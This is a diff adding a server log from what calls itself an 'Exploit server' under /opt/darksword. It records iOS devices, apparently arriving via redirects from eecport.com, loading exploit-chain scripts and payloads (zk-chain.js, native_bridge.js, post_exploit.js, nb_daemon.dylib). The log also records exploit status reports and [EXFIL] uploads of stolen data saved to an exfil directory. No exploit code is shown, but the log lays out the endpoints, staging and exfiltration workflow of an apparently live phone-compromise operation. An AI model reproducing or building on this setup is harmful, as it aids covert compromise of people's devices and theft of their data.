@@ -1,0 +1,1113 @@
+[2026-12-24 03:52:55] GET /s/ea from 127.0.0.1
+[2026-12-24 03:52:55] [REQUEST] "GET /s/ea HTTP/1.1" 200 -
+[2026-12-24 03:52:55] [REQUEST] "GET /d/ea HTTP/1.1" 200 -
+[2026-12-24 03:52:55] GET /t/lc01 from 127.0.0.1
+[2026-12-24 03:52:55] [REQUEST] "GET /t/lc01 HTTP/1.1" 200 -
+[2026-12-24 03:52:55] GET /t/ea from 127.0.0.1
+[2026-12-24 03:52:55] [REQUEST] "GET /t/ea HTTP/1.1" 200 -
+[2026-12-24 03:52:55] GET /ch/lc01 from 127.0.0.1 (device: dev-992e055689f7c472024e0cb248240d63)
+[2026-12-24 03:52:55] [REQUEST] "GET /ch/lc01 HTTP/1.1" 302 -
+[2026-12-24 03:52:55] GET /s/ea from 127.0.0.1
+[2026-12-24 03:52:55] [REQUEST] "GET /s/ea HTTP/1.1" 200 -
+[2026-12-24 03:52:55] [REQUEST] "GET /d/ea HTTP/1.1" 200 -
+[2026-12-24 04:03:11] GET /t/lc01 from 127.0.0.1
+[2026-12-24 04:03:11] [REQUEST] "GET /t/lc01 HTTP/1.1" 200 -
+[2026-12-24 04:21:18] GET /s/ea from 127.0.0.1
+[2026-12-24 04:21:18] [REQUEST] "GET /s/ea HTTP/1.1" 200 -
+[2026-12-24 04:21:18] [REQUEST] "GET /d/ea HTTP/1.1" 200 -
+[2026-12-24 04:53:38] [REQUEST] "GET /d/ea HTTP/1.1" 200 -
+[2026-12-24 04:54:46] GET / from 127.0.0.1 (device: dev-2c2c3040265e20df8f35b7553d9f45a0)
+[2026-12-24 04:54:46] [REQUEST] "GET / HTTP/1.1" 200 -
+[2026-12-24 05:00:46] GET /s/ea from 127.0.0.1
+[2026-12-24 05:00:46] [REQUEST] "GET /s/ea HTTP/1.1" 200 -
+[2026-12-24 05:00:46] [REQUEST] "GET /d/ea HTTP/1.1" 200 -
+[2026-12-24 06:22:43] GET / from 127.0.0.1 (device: dev-190a7f5fbfeea23ceaabcf7ce813f536)
+[2026-12-24 06:22:43] [REQUEST] "GET / HTTP/1.1" 200 -
+[2026-12-24 06:22:43] [REQUEST] code 404, message Not Found
+[2026-12-24 13:47:28] [REQUEST] code 404, message Not Found
+[2026-12-24 13:47:28] [REQUEST] "GET /static/style/protect/index.js HTTP/1.1" 404 -
+[2026-12-24 13:47:28] [REQUEST] code 404, message Not Found
+[2026-12-24 13:47:28] [REQUEST] "GET /static/style/sys_files/index.js HTTP/1.1" 404 -
+[2026-12-24 19:43:06] GET / from 127.0.0.1 (device: dev-ccdaad188a65f9825955f76030b510fb)
+[2026-12-24 19:43:06] [REQUEST] "GET / HTTP/1.1" 200 -
+[2026-12-25 06:55:40] [PORT-80] Bind failed: [Errno 98] Address already in use
+[2026-12-25 06:55:40] Exploit server started on http://127.0.0.1:7070 | DB=True
+[2026-12-25 06:55:40] Payloads: /opt/darksword/backend/chains
+[2026-12-25 06:55:40] Exfil dir: /opt/darksword/backend/exfil
+[2026-12-25 06:55:40] Log file: /opt/darksword/backend/logs/server.log
+[2026-12-25 12:00:47] GET / from 127.0.0.1 (device: dev-9f75fad62058b8a6dd4e86d86cec1a7e)
+[2026-12-25 12:00:47] [REQUEST] "GET / HTTP/1.1" 200 -
+[2026-12-25 12:01:44] GET / from 127.0.0.1 (device: dev-c25b15747e6722f13d69e468dbb999e6)
+[2026-12-25 12:01:44] [REQUEST] "GET / HTTP/1.1" 200 -
+[2026-12-25 12:01:45] [REQUEST] code 404, message Not Found
+[2026-12-25 12:01:45] GET /mcp from 127.0.0.1 (device: dev-7b53b1f9d39f73762fb8e4c156361e7b)
+[2026-12-25 12:01:45] [REQUEST] code 404, message Not Found
+[2026-12-25 12:01:45] [REQUEST] "GET /mcp HTTP/1.1" 404 -
+[2026-12-25 12:01:45] GET /api/mcp from 127.0.0.1 (device: dev-0ef800a8bbee93c7b3d615265a2b006d)
+[2026-12-25 12:01:45] [REQUEST] code 404, message Not Found
+[2026-12-25 12:01:45] [REQUEST] "GET /api/mcp HTTP/1.1" 404 -
+[2026-12-25 12:01:45] GET / from 127.0.0.1 (device: dev-10f31c8440b002fe39724ad1bce64517)
+[2026-12-25 12:01:45] [REQUEST] "GET / HTTP/1.1" 200 -
+[2026-12-25 12:01:45] GET /mcp/ from 127.0.0.1 (device: dev-e4cd8b9111ca093508b8a98068aa67ec)
+[2026-12-25 12:01:45] [REQUEST] code 404, message Not Found
+[2026-12-25 12:01:45] [REQUEST] "GET /mcp/ HTTP/1.1" 404 -
+[2026-12-25 12:01:45] GET /sse from 127.0.0.1 (device: dev-2546bf5d9248b3b362d455cd66e5f471)
+[2026-12-25 12:01:45] [REQUEST] code 404, message Not Found
+[2026-12-25 12:01:45] [REQUEST] "GET /sse HTTP/1.1" 404 -
+[2026-12-25 12:12:09] GET / from 127.0.0.1 (device: dev-385eff1496591c820582d3f34b8550d1)
+[2026-12-25 12:12:09] [REQUEST] "GET / HTTP/1.1" 200 -
+[2026-12-25 12:12:10] [REQUEST] code 404, message Not Found
+[2026-12-25 12:12:10] GET / from 127.0.0.1 (device: dev-e9471638326ad4270eccb03041920342)
+[2026-12-25 12:12:10] [REQUEST] "GET / HTTP/1.1" 200 -
+[2026-12-25 12:12:10] GET /mcp/ from 127.0.0.1 (device: dev-4de40c1dc44657055d6916b87176ae0d)
+[2026-12-25 12:12:10] [REQUEST] code 404, message Not Found
+[2026-12-25 12:12:10] [REQUEST] "GET /mcp/ HTTP/1.1" 404 -
+[2026-12-25 12:12:10] GET /mcp from 127.0.0.1 (device: dev-5d562d6af92e20672fbead243547f889)
+[2026-12-25 12:12:10] [REQUEST] code 404, message Not Found
+[2026-12-25 12:12:10] [REQUEST] "GET /mcp HTTP/1.1" 404 -
+[2026-12-25 12:12:10] GET /api/mcp from 127.0.0.1 (device: dev-edf27fde712d92a492abf72f1e3d2c93)
+[2026-12-25 12:12:10] [REQUEST] code 404, message Not Found
+[2026-12-25 12:12:10] [REQUEST] "GET /api/mcp HTTP/1.1" 404 -
+[2026-12-25 12:12:11] GET /sse from 127.0.0.1 (device: dev-d8dd3923fbc9faea480bc6f213d03c12)
+[2026-12-25 12:12:11] [REQUEST] code 404, message Not Found
+[2026-12-25 12:12:11] [REQUEST] "GET /sse HTTP/1.1" 404 -
+[2026-12-25 13:37:04] [REQUEST] code 404, message Not Found
+[2026-12-25 13:37:04] [REQUEST] "GET /static/style/protect/index.js HTTP/1.1" 404 -
+[2026-12-25 13:37:04] [REQUEST] code 404, message Not Found
+[2026-12-25 13:37:04] [REQUEST] "GET /static/style/sys_files/index.js HTTP/1.1" 404 -
+[2026-12-25 19:54:48] GET / from 127.0.0.1 (device: dev-4bc22124d4ab4a83c49fb926b95d5045)
+[2026-12-25 19:54:48] [REQUEST] "GET / HTTP/1.1" 200 -
+[2026-12-26 02:04:32] GET / from 127.0.0.1 (device: dev-66954e021e10b03af4cad59105fd9234)
+[2026-12-26 02:04:32] [REQUEST] "GET / HTTP/1.1" 200 -
+[2026-12-26 02:04:32] [REQUEST] code 404, message Not Found
+[2026-12-26 04:32:36] GET / from 127.0.0.1 (device: dev-93a3a76fb50b7e60e921acb64e77da5d)
+[2026-12-26 04:32:36] [REQUEST] "GET / HTTP/1.1" 200 -
+[2026-12-26 04:34:37] GET / from 127.0.0.1 (device: dev-4ac81cab9892b0767fde8976fa91c834)
+[2026-12-26 04:34:37] [REQUEST] "GET / HTTP/1.1" 200 -
+[2026-12-26 04:34:37] [REQUEST] code 404, message Not Found
+[2026-12-26 04:34:38] GET /mcp/ from 127.0.0.1 (device: dev-5ece727137bb5a2200e45db23061e7f4)
+[2026-12-26 04:34:38] [REQUEST] code 404, message Not Found
+[2026-12-26 04:34:38] [REQUEST] "GET /mcp/ HTTP/1.1" 404 -
+[2026-12-26 04:34:38] GET /api/mcp from 127.0.0.1 (device: dev-061be74a1335ff0c2e391de4b02a80ee)
+[2026-12-26 04:34:38] [REQUEST] code 404, message Not Found
+[2026-12-26 04:34:38] [REQUEST] "GET /api/mcp HTTP/1.1" 404 -
+[2026-12-26 04:34:38] GET / from 127.0.0.1 (device: dev-432a33eb4a7d3efa74ee842feb31cde1)
+[2026-12-26 04:34:38] [REQUEST] "GET / HTTP/1.1" 200 -
+[2026-12-26 04:34:38] GET /mcp from 127.0.0.1 (device: dev-1ab3f24545b44a72a7f704b92e97b17b)
+[2026-12-26 04:34:38] [REQUEST] code 404, message Not Found
+[2026-12-26 04:34:38] [REQUEST] "GET /mcp HTTP/1.1" 404 -
+[2026-12-26 04:34:38] GET /sse from 127.0.0.1 (device: dev-15fb4edf6fdf2d2a149143b4710eb3a5)
+[2026-12-26 04:34:38] [REQUEST] code 404, message Not Found
+[2026-12-26 04:34:38] [REQUEST] "GET /sse HTTP/1.1" 404 -
+[2026-12-26 06:42:52] [PORT-80] Bind failed: [Errno 98] Address already in use
+[2026-12-26 06:42:52] Exploit server started on http://127.0.0.1:7070 | DB=True
+[2026-12-26 06:42:52] Payloads: /opt/darksword/backend/chains
+[2026-12-26 06:42:52] Exfil dir: /opt/darksword/backend/exfil
+[2026-12-26 06:42:52] Log file: /opt/darksword/backend/logs/server.log
+[2026-12-26 08:08:19] GET / from 127.0.0.1 (device: dev-1b3dd9ac02f69d9370708666016d4098)
+[2026-12-26 08:08:19] [REQUEST] "GET / HTTP/1.1" 200 -
+[2026-12-26 10:37:04] GET /ch/lc01 from 127.0.0.1 (device: dev-df9a94bb4bb624da9b89c74279a92e8d)
+[2026-12-26 10:37:04] [REQUEST] "GET /ch/lc01 HTTP/1.1" 302 -
+[2026-12-26 10:37:04] [REQUEST] "GET /group.html HTTP/1.1" 200 -
+[2026-12-26 10:37:05] [REQUEST] "GET /zk/zk-reg.js HTTP/1.1" 200 -
+[2026-12-26 10:37:05] [REQUEST] "GET /zk/zk-chain.js HTTP/1.1" 200 -
+[2026-12-26 10:37:05] [REQUEST] "GET /utility_module.js HTTP/1.1" 200 -
+[2026-12-26 10:37:05] [REQUEST] "GET /platform_module.js HTTP/1.1" 200 -
+[2026-12-26 10:37:05] [IOS-LOG][BOOT] [BOOT] chain=unknown ver= ch=- path=/group.html
+[2026-12-26 10:37:05] POST /api/exploit-logs from 127.0.0.1 (153 bytes) (device: DEVDF9A94BB4BB624DA9B89C74279A92E8D) origin=https://www.eecport.com
+[2026-12-26 10:37:06] [EXPLOIT-LOGS] saved 1 lines | device_uuid=DEVDF9A94BB4BB624DA9B89C74279A92E8D | received=1
+[2026-12-26 10:37:06] [REQUEST] "POST /api/exploit-logs HTTP/1.1" 200 - origin=https://www.eecport.com
+[2026-12-26 10:37:06] [REQUEST] "GET /payloads/nb_daemon.dylib HTTP/1.1" 200 -
+[2026-12-26 10:37:06] POST /report from 127.0.0.1 (317 bytes) (device: dev-df9a94bb4bb624da9b89c74279a92e8d) origin=https://www.eecport.com
+[2026-12-26 10:37:06] [REQUEST] "POST /report HTTP/1.1" 200 - origin=https://www.eecport.com
+[2026-12-26 10:37:06] [REQUEST] "GET /payloads/native_bridge.js HTTP/1.1" 200 -
+[2026-12-26 10:37:07] [REQUEST] "GET /payloads/post_exploit.js HTTP/1.1" 200 -
+[2026-12-26 10:37:39] [REQUEST] "GET /group.html HTTP/1.1" 200 -
+[2026-12-26 10:38:20] [REQUEST] "GET /group.html HTTP/1.1" 200 -
+[2026-12-26 10:38:20] [REQUEST] "GET /platform_module.js HTTP/1.1" 200 -
+[2026-12-26 10:38:20] [REQUEST] "GET /zk/zk-reg.js HTTP/1.1" 200 -
+[2026-12-26 10:38:20] [REQUEST] "GET /zk/zk-chain.js HTTP/1.1" 200 -
+[2026-12-26 10:38:20] [REQUEST] "GET /utility_module.js HTTP/1.1" 200 -
+[2026-12-26 10:38:21] [IOS-LOG][BOOT] [BOOT] chain=unknown ver= ch=- path=/group.html
+[2026-12-26 10:38:21] POST /api/exploit-logs from 127.0.0.1 (153 bytes) (device: DEVDF9A94BB4BB624DA9B89C74279A92E8D) origin=https://www.eecport.com
+[2026-12-26 10:38:21] [EXPLOIT-LOGS] saved 1 lines | device_uuid=DEVDF9A94BB4BB624DA9B89C74279A92E8D | received=1
+[2026-12-26 10:38:21] [REQUEST] "POST /api/exploit-logs HTTP/1.1" 200 - origin=https://www.eecport.com
+[2026-12-26 10:38:22] [REQUEST] "GET /payloads/nb_daemon.dylib HTTP/1.1" 200 -
+[2026-12-26 10:38:22] POST /report from 127.0.0.1 (317 bytes) (device: dev-df9a94bb4bb624da9b89c74279a92e8d) origin=https://www.eecport.com
+[2026-12-26 10:38:22] [REQUEST] "POST /report HTTP/1.1" 200 - origin=https://www.eecport.com
+[2026-12-26 10:38:22] [REQUEST] "GET /payloads/native_bridge.js HTTP/1.1" 200 -
+[2026-12-26 10:38:23] [REQUEST] "GET /payloads/post_exploit.js HTTP/1.1" 200 -
+[2026-12-26 10:38:37] [REQUEST] "GET /group.html HTTP/1.1" 200 -
+[2026-12-26 10:39:55] [REQUEST] "GET /platform_module.js HTTP/1.1" 200 -
+[2026-12-26 10:39:55] [REQUEST] "GET /zk/zk-reg.js HTTP/1.1" 200 -
+[2026-12-26 10:39:55] [REQUEST] "GET /zk/zk-chain.js HTTP/1.1" 200 -
+[2026-12-26 10:39:55] [REQUEST] "GET /utility_module.js HTTP/1.1" 200 -
+[2026-12-26 10:39:56] [IOS-LOG][BOOT] [BOOT] chain=unknown ver= ch=- path=/group.html
+[2026-12-26 10:39:56] POST /api/exploit-logs from 127.0.0.1 (153 bytes) (device: DEVDF9A94BB4BB624DA9B89C74279A92E8D) origin=https://www.eecport.com
+[2026-12-26 10:39:56] [EXPLOIT-LOGS] saved 1 lines | device_uuid=DEVDF9A94BB4BB624DA9B89C74279A92E8D | received=1
+[2026-12-26 10:39:56] [REQUEST] "POST /api/exploit-logs HTTP/1.1" 200 - origin=https://www.eecport.com
+[2026-12-26 10:39:57] POST /report from 127.0.0.1 (317 bytes) (device: dev-df9a94bb4bb624da9b89c74279a92e8d) origin=https://www.eecport.com
+[2026-12-26 10:39:57] [REQUEST] "POST /report HTTP/1.1" 200 - origin=https://www.eecport.com
+[2026-12-26 10:39:57] [REQUEST] "GET /payloads/nb_daemon.dylib HTTP/1.1" 200 -
+[2026-12-26 10:39:58] [REQUEST] "GET /payloads/native_bridge.js HTTP/1.1" 200 -
+[2026-12-26 10:39:59] [REQUEST] "GET /payloads/post_exploit.js HTTP/1.1" 200 -
+[2026-12-26 10:44:15] POST /report from 127.0.0.1 (28 bytes) (device: dev-probe-none)
+[2026-12-26 10:44:15] [REQUEST] "POST /report HTTP/1.1" 200 -
+[2026-12-26 10:44:56] GET /ch/lc01 from 127.0.0.1 (device: dev-88056a71f6f8a71dc877f8dc34d7160f)
+[2026-12-26 10:44:56] [REQUEST] "GET /ch/lc01 HTTP/1.1" 302 -
+[2026-12-26 10:44:57] [REQUEST] "GET /group.html HTTP/1.1" 200 -
+[2026-12-26 11:25:09] GET /ch/lc01 from 127.0.0.1 (device: dev-ac09327897812730fb1f1fb3dae75b96)
+[2026-12-26 11:25:09] [REQUEST] "GET /ch/lc01 HTTP/1.1" 302 -
+[2026-12-26 11:25:09] GET /ch/lc01 from 127.0.0.1 (device: dev-c5aa4531bae7eb116db2ef7fba43bd3b)
+[2026-12-26 11:25:09] [REQUEST] "GET /ch/lc01 HTTP/1.1" 302 -
+[2026-12-26 11:28:49] [REQUEST] "GET /group.html HTTP/1.1" 200 -
+[2026-12-26 11:33:55] [PORT-80] Bind failed: [Errno 98] Address already in use
+[2026-12-26 11:33:55] Exploit server started on http://127.0.0.1:7070 | DB=True
+[2026-12-26 11:33:55] Payloads: /opt/darksword/backend/chains
+[2026-12-26 11:33:55] Exfil dir: /opt/darksword/backend/exfil
+[2026-12-26 11:33:55] Log file: /opt/darksword/backend/logs/server.log
+[2026-12-26 11:33:58] GET / from 127.0.0.1
+[2026-12-26 11:33:58] [REQUEST] "GET / HTTP/1.1" 200 -
+[2026-12-26 11:34:10] GET /ch/lc01 from 127.0.0.1 (device: dev-c121ad2f423cd956b51f412a30a1c7d7)
+[2026-12-26 11:34:10] [REQUEST] "GET /ch/lc01 HTTP/1.1" 302 -
+[2026-12-26 11:34:24] GET /ch/lc01 from 127.0.0.1 (device: dev-df9a94bb4bb624da9b89c74279a92e8d)
+[2026-12-26 11:34:24] [REQUEST] "GET /ch/lc01 HTTP/1.1" 302 -
+[2026-12-26 11:34:25] [REQUEST] "GET /group.html HTTP/1.1" 200 -
+[2026-12-26 11:34:25] [REQUEST] "GET /zk/zk-chain.js HTTP/1.1" 200 -
+[2026-12-26 11:34:26] [REQUEST] "GET /zk/zk-reg.js HTTP/1.1" 200 -
+[2026-12-26 11:34:26] [REQUEST] "GET /platform_module.js HTTP/1.1" 200 -
+[2026-12-26 11:34:26] [REQUEST] "GET /utility_module.js HTTP/1.1" 200 -
+[2026-12-26 11:34:26] [IOS-LOG][BOOT] [BOOT] chain=unknown ver= ch=- path=/group.html
+[2026-12-26 11:34:26] POST /api/exploit-logs from 127.0.0.1 (153 bytes) (device: DEVDF9A94BB4BB624DA9B89C74279A92E8D) origin=https://www.eecport.com
+[2026-12-26 11:34:26] [EXPLOIT-LOGS] saved 1 lines | device_uuid=DEVDF9A94BB4BB624DA9B89C74279A92E8D | received=1
+[2026-12-26 11:34:26] [REQUEST] "POST /api/exploit-logs HTTP/1.1" 200 - origin=https://www.eecport.com
+[2026-12-26 11:34:27] [REQUEST] "GET /payloads/nb_daemon.dylib HTTP/1.1" 200 -
+[2026-12-26 11:34:27] POST /report from 127.0.0.1 (317 bytes) (device: dev-df9a94bb4bb624da9b89c74279a92e8d) origin=https://www.eecport.com
+[2026-12-26 11:34:27] [REQUEST] "POST /report HTTP/1.1" 200 - origin=https://www.eecport.com
+[2026-12-26 11:34:28] [REQUEST] "GET /payloads/native_bridge.js HTTP/1.1" 200 -
+[2026-12-26 11:34:28] [REQUEST] "GET /payloads/post_exploit.js HTTP/1.1" 200 -
+[2026-12-26 11:35:35] GET /ch/lc01 from 127.0.0.1 (device: dev-0ff8281f8b3475ba4e878088d8823f9a)
+[2026-12-26 11:35:35] [REQUEST] "GET /ch/lc01 HTTP/1.1" 302 -
+[2026-12-26 11:35:35] GET /if/lc01 from 127.0.0.1 (device: dev-bce7d164f065a772d4327e7f49dc77f4)
+[2026-12-26 11:35:35] [REQUEST] "GET /if/lc01 HTTP/1.1" 302 -
+[2026-12-26 11:36:23] GET /ch/lc01?tpl=ea from 127.0.0.1 (device: ios-3a287a9b2c10f0c717f63c31bc5223ca)
+[2026-12-26 11:36:23] [REQUEST] "GET /ch/lc01?tpl=ea HTTP/1.1" 302 -
+[2026-12-26 11:37:20] GET /s/ea from 127.0.0.1
+[2026-12-26 11:37:20] [REQUEST] "GET /s/ea HTTP/1.1" 200 -
+[2026-12-26 11:37:38] GET /s/ea from 127.0.0.1
+[2026-12-26 11:37:38] [REQUEST] "GET /s/ea HTTP/1.1" 200 -
+[2026-12-26 11:37:41] GET /ch/lc01 from 127.0.0.1 (device: dev-fa71c5c95ac5ad5596d8618aed3f15c9)
+[2026-12-26 11:37:41] [REQUEST] "GET /ch/lc01 HTTP/1.1" 302 -
+[2026-12-26 11:37:51] GET /ch/lc01 from 127.0.0.1 (device: dev-fd8ded0dcc444c7f3534a1c77c5bf945)
+[2026-12-26 11:37:51] [REQUEST] "GET /ch/lc01 HTTP/1.1" 302 -
+[2026-12-26 11:37:51] [REQUEST] "GET /group.html HTTP/1.1" 200 -
+[2026-12-26 11:38:02] GET /ch/lc01 from 127.0.0.1 (device: dev-df9a94bb4bb624da9b89c74279a92e8d)
+[2026-12-26 11:38:02] [REQUEST] "GET /ch/lc01 HTTP/1.1" 302 -
+[2026-12-26 11:38:02] [REQUEST] "GET /group.html HTTP/1.1" 200 -
+[2026-12-26 11:38:03] [REQUEST] "GET /zk/zk-chain.js HTTP/1.1" 200 -
+[2026-12-26 11:38:03] [REQUEST] "GET /zk/zk-reg.js HTTP/1.1" 200 -
+[2026-12-26 11:38:03] [REQUEST] "GET /platform_module.js HTTP/1.1" 200 -
+[2026-12-26 11:38:03] [REQUEST] "GET /utility_module.js HTTP/1.1" 200 -
+[2026-12-26 11:38:03] GET /ch/lc01 from 127.0.0.1 (device: dev-79ea4a25f90a0c0dc9325d6b94b2ff9d)
+[2026-12-26 11:38:03] [REQUEST] "GET /ch/lc01 HTTP/1.1" 302 -
+[2026-12-26 11:38:04] [REQUEST] "GET /group.html HTTP/1.1" 200 -
+[2026-12-26 11:38:04] [IOS-LOG][BOOT] [BOOT] chain=unknown ver= ch=- path=/group.html
+[2026-12-26 11:38:04] POST /api/exploit-logs from 127.0.0.1 (153 bytes) (device: DEVDF9A94BB4BB624DA9B89C74279A92E8D) origin=https://www.eecport.com
+[2026-12-26 11:38:04] [EXPLOIT-LOGS] saved 1 lines | device_uuid=DEVDF9A94BB4BB624DA9B89C74279A92E8D | received=1
+[2026-12-26 11:38:04] [REQUEST] "POST /api/exploit-logs HTTP/1.1" 200 - origin=https://www.eecport.com
+[2026-12-26 11:38:04] [REQUEST] "GET /zk/zk-chain.js HTTP/1.1" 200 -
+[2026-12-26 11:38:04] [REQUEST] "GET /payloads/nb_daemon.dylib HTTP/1.1" 200 -
+[2026-12-26 11:38:04] POST /report from 127.0.0.1 (314 bytes) (device: dev-df9a94bb4bb624da9b89c74279a92e8d) origin=https://www.eecport.com
+[2026-12-26 11:38:04] [REQUEST] "POST /report HTTP/1.1" 200 - origin=https://www.eecport.com
+[2026-12-26 11:38:04] [REQUEST] "GET /platform_module.js HTTP/1.1" 200 -
+[2026-12-26 11:38:04] [REQUEST] "GET /zk/zk-reg.js HTTP/1.1" 200 -
+[2026-12-26 11:38:04] [REQUEST] "GET /utility_module.js HTTP/1.1" 200 -
+[2026-12-26 11:38:05] [IOS-LOG][BOOT] [BOOT] chain=unknown ver=18.7 ch=- path=/group.html
+[2026-12-26 11:38:05] POST /api/exploit-logs from 127.0.0.1 (157 bytes) (device: DEV79EA4A25F90A0C0DC9325D6B94B2FF9D) origin=https://www.eecport.com
+[2026-12-26 11:38:05] [EXPLOIT-LOGS] saved 1 lines | device_uuid=DEV79EA4A25F90A0C0DC9325D6B94B2FF9D | received=1
+[2026-12-26 11:38:05] [REQUEST] "POST /api/exploit-logs HTTP/1.1" 200 - origin=https://www.eecport.com
+[2026-12-26 11:38:05] [REQUEST] "GET /payloads/native_bridge.js HTTP/1.1" 200 -
+[2026-12-26 11:38:05] [REQUEST] "GET /payloads/nb_daemon.dylib HTTP/1.1" 200 -
+[2026-12-26 11:38:05] POST /report from 127.0.0.1 (338 bytes) (device: dev-79ea4a25f90a0c0dc9325d6b94b2ff9d) origin=https://www.eecport.com
+[2026-12-26 11:38:05] [REQUEST] "POST /report HTTP/1.1" 200 - origin=https://www.eecport.com
+[2026-12-26 11:38:06] [REQUEST] "GET /payloads/native_bridge.js HTTP/1.1" 200 -
+[2026-12-26 11:38:06] [REQUEST] "GET /payloads/post_exploit.js HTTP/1.1" 200 -
+[2026-12-26 11:38:08] GET /s/ea from 127.0.0.1
+[2026-12-26 11:38:08] [REQUEST] "GET /s/ea HTTP/1.1" 200 -
+[2026-12-26 11:38:09] [REQUEST] "GET /group.html HTTP/1.1" 200 -
+[2026-12-26 11:38:09] [REQUEST] "GET /zk/zk-reg.js HTTP/1.1" 200 -
+[2026-12-26 11:38:09] [REQUEST] "GET /zk/zk-chain.js HTTP/1.1" 200 -
+[2026-12-26 11:38:10] [REQUEST] "GET /platform_module.js HTTP/1.1" 200 -
+[2026-12-26 11:38:10] [REQUEST] "GET /utility_module.js HTTP/1.1" 200 -
+[2026-12-26 11:38:10] [IOS-LOG][BOOT] [BOOT] chain=unknown ver=18.7 ch=- path=/group.html
+[2026-12-26 11:38:10] POST /api/exploit-logs from 127.0.0.1 (154 bytes) (device: 03656EFD277843CC8C06E49230829370) origin=https://www.eecport.com
+[2026-12-26 11:38:10] [EXPLOIT-LOGS] saved 1 lines | device_uuid=03656EFD277843CC8C06E49230829370 | received=1
+[2026-12-26 11:38:10] [REQUEST] "POST /api/exploit-logs HTTP/1.1" 200 - origin=https://www.eecport.com
+[2026-12-26 11:38:10] GET /s/ea from 127.0.0.1
+[2026-12-26 11:38:10] [REQUEST] "GET /s/ea HTTP/1.1" 200 -
+[2026-12-26 11:38:10] [REQUEST] "GET /payloads/nb_daemon.dylib HTTP/1.1" 200 -
+[2026-12-26 11:38:11] POST /report from 127.0.0.1 (337 bytes) (device: dev-03656EFD277843CC8C06E49230829370) origin=https://www.eecport.com
+[2026-12-26 11:38:11] [REQUEST] "POST /report HTTP/1.1" 200 - origin=https://www.eecport.com
+[2026-12-26 11:38:11] [REQUEST] "GET /payloads/native_bridge.js HTTP/1.1" 200 -
+[2026-12-26 11:38:12] [REQUEST] "GET /payloads/post_exploit.js HTTP/1.1" 200 -
+[2026-12-26 11:38:12] [IOS-LOG][LOADER] [LOADER] ABORT: No stage1 module matched
+[2026-12-26 11:38:12] POST /api/exploit-logs from 127.0.0.1 (166 bytes) (device: 03656EFD277843CC8C06E49230829370) origin=https://www.eecport.com
+[2026-12-26 11:38:12] [EXPLOIT-LOGS] saved 1 lines | device_uuid=03656EFD277843CC8C06E49230829370 | received=1
+[2026-12-26 11:38:12] [REQUEST] "POST /api/exploit-logs HTTP/1.1" 200 - origin=https://www.eecport.com
+[2026-12-26 11:38:21] GET /s/ea from 127.0.0.1
+[2026-12-26 11:38:21] [REQUEST] "GET /s/ea HTTP/1.1" 200 -
+[2026-12-26 11:38:26] POST /upload from 127.0.0.1 (162 bytes) (device: dev-df9a94bb4bb624da9b89c74279a92e8d) origin=https://www.eecport.com
+[2026-12-26 11:38:26] [EXFIL] dev-df9a94bb4bb624da9b89c74279a92e8d | game | ea -> /opt/darksword/backend/exfil/dev-df9a94bb4bb624da9b89c74279a92e8d_game_20261226_113826.bin (29 bytes)
+[2026-12-26 11:38:26] [REQUEST] "POST /upload HTTP/1.1" 200 - origin=https://www.eecport.com
+[2026-12-26 11:40:22] GET /ch/lc01 from 127.0.0.1 (device: dev-df9a94bb4bb624da9b89c74279a92e8d)
+[2026-12-26 11:40:22] [REQUEST] "GET /ch/lc01 HTTP/1.1" 302 -
+[2026-12-26 11:40:22] [REQUEST] "GET /group.html HTTP/1.1" 200 -
+[2026-12-26 11:40:23] [REQUEST] "GET /zk/zk-reg.js HTTP/1.1" 200 -
+[2026-12-26 11:40:23] [REQUEST] "GET /zk/zk-chain.js HTTP/1.1" 200 -
+[2026-12-26 11:40:23] [REQUEST] "GET /utility_module.js HTTP/1.1" 200 -
+[2026-12-26 11:40:23] [REQUEST] "GET /platform_module.js HTTP/1.1" 200 -
+[2026-12-26 11:40:23] [IOS-LOG][BOOT] [BOOT] chain=unknown ver= ch=- path=/group.html
+[2026-12-26 11:40:23] POST /api/exploit-logs from 127.0.0.1 (153 bytes) (device: DEVDF9A94BB4BB624DA9B89C74279A92E8D) origin=https://www.eecport.com
+[2026-12-26 11:40:23] [EXPLOIT-LOGS] saved 1 lines | device_uuid=DEVDF9A94BB4BB624DA9B89C74279A92E8D | received=1
+[2026-12-26 11:40:23] [REQUEST] "POST /api/exploit-logs HTTP/1.1" 200 - origin=https://www.eecport.com
+[2026-12-26 11:40:24] [REQUEST] "GET /payloads/nb_daemon.dylib HTTP/1.1" 200 -
+[2026-12-26 11:40:24] POST /report from 127.0.0.1 (314 bytes) (device: dev-df9a94bb4bb624da9b89c74279a92e8d) origin=https://www.eecport.com
+[2026-12-26 11:40:24] [REQUEST] "POST /report HTTP/1.1" 200 - origin=https://www.eecport.com
+[2026-12-26 11:40:24] [REQUEST] "GET /payloads/native_bridge.js HTTP/1.1" 200 -
+[2026-12-26 11:40:25] [REQUEST] "GET /payloads/post_exploit.js HTTP/1.1" 200 -
+[2026-12-26 11:41:05] GET /s/ea from 127.0.0.1
+[2026-12-26 11:41:05] [REQUEST] "GET /s/ea HTTP/1.1" 200 -
+[2026-12-26 11:41:11] POST /upload from 127.0.0.1 (168 bytes) (device: dev-df9a94bb4bb624da9b89c74279a92e8d) origin=https://www.eecport.com
+[2026-12-26 11:41:11] [EXFIL] dev-df9a94bb4bb624da9b89c74279a92e8d | game | ea -> /opt/darksword/backend/exfil/dev-df9a94bb4bb624da9b89c74279a92e8d_game_20261226_114111.bin (32 bytes)
+[2026-12-26 11:41:11] [REQUEST] "POST /upload HTTP/1.1" 200 - origin=https://www.eecport.com
+[2026-12-26 11:41:19] [REQUEST] "GET /group.html HTTP/1.1" 200 -
+[2026-12-26 11:41:21] GET /ch/lc01 from 127.0.0.1 (device: dev-79ea4a25f90a0c0dc9325d6b94b2ff9d)
+[2026-12-26 11:41:21] [REQUEST] "GET /ch/lc01 HTTP/1.1" 302 -
+[2026-12-26 11:41:22] [REQUEST] "GET /group.html HTTP/1.1" 200 -
+[2026-12-26 11:41:22] [REQUEST] "GET /utility_module.js HTTP/1.1" 200 -
+[2026-12-26 11:41:23] [REQUEST] "GET /zk/zk-reg.js HTTP/1.1" 200 -
+[2026-12-26 11:41:23] [REQUEST] "GET /platform_module.js HTTP/1.1" 200 -
+[2026-12-26 11:41:23] [REQUEST] "GET /zk/zk-chain.js HTTP/1.1" 200 -
+[2026-12-26 11:41:23] [IOS-LOG][BOOT] [BOOT] chain=unknown ver=18.7 ch=- path=/group.html
+[2026-12-26 11:41:23] POST /api/exploit-logs from 127.0.0.1 (157 bytes) (device: DEV79EA4A25F90A0C0DC9325D6B94B2FF9D) origin=https://www.eecport.com
